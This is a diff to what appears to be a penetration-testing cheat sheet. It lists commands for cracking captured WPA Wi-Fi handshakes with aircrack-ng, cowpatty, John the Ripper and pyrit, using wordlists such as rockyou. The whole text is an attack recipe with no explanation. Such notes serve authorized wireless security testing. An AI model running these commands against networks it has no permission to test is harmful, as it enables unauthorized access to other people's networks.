@@ -159,24 +159,43 @@ aircrack-ng -0 -w /usr/share/wordlist/rockyou.txt wpa.cap
 
 # Crackers
 ## Aircrack
+
 aircrack-ng -0 -w /usr/share/wordlist/rockyou.txt wpa.cap
 
+## Cowpatty
+
 cowpatty -r <wpa.cap> -f <wordlist> -2 -s <essid>
+
 genpmk -f <wordlist> -d <hashes filename> -s <essid>
+
 cowpatty -r <wpa.cap> -d <hashes filename> -2 -s <essid>
 
+## John
+
 cd /pentest/passwords/john/
+
 nano john.conf : look out for second half of split passwords
 below add in $[0-9]$[0-9]$[0-9]
+
 ./john --wordlist=<wordlist> --rules --stdout | aircrack-ng -0 -e <essid> -w - <wpa.cap>
 
+## Pyrit
+
 pyrit -r wpa.cap analyse
+
 pyrit -r wpa.cap -o wpastripped.cap strip
+
 pyrit -r wpastripped.cap -i
+
 pyrit -i password.lst import_passwords
+
 pyrit eval
+
 pyrit -e wifu create_essid
+
 pyrit eval
+
 pyrit batch
+
 pyrit -r wpastrip.cap attack_db
 
